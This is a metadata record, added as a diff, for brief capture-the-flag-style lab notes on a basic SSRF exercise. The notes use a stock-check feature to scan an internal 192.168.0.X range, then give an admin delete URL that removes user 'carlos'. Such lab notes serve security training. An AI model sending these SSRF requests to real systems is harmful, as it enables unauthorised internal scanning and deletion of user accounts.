@@ -1,0 +1,18 @@
+id: wsa/ssrf/lab-02/notes.txt
+title: Notes
+category: Payloads
+tool: null
+vuln_class: Ssrf
+tags:
+- wsa
+- ssrf
+source_repo: Web-Security-Academy-Series
+source_path: ssrf/lab-02/notes.txt
+source_url: https://github.com/LinuxUser255/Web-Security-Academy-Series/blob/main/ssrf/lab-02/notes.txt
+source_license: GPL-3.0-or-later
+upstream_hash: 461799c3a9558a2927da78f8dc79648545d1ba7691a1e8fa6f83a2063f4298ab
+ingest_hash: 461799c3a9558a2927da78f8dc79648545d1ba7691a1e8fa6f83a2063f4298ab
+canonical: false
+flagged_for_review: false
+pending_upstream_hash: ''
+body_md: "Lab #2 - Basic SSRF against another back-end system\n\nVulnerable feature - stock check functionality\n\nGoal -  use the stock check functionality to scan the internal 192.168.0.X range for an admin interface on port 8080, then use it to delete the user carlos. \n\nAnalysis:\n\napplication running on: http://192.168.0.190:8080/admin\n\ndelete carlos: http://192.168.0.190:8080/admin/delete?username=carlos\n\npython3 script.py <url>\n\n192.168.0.255"
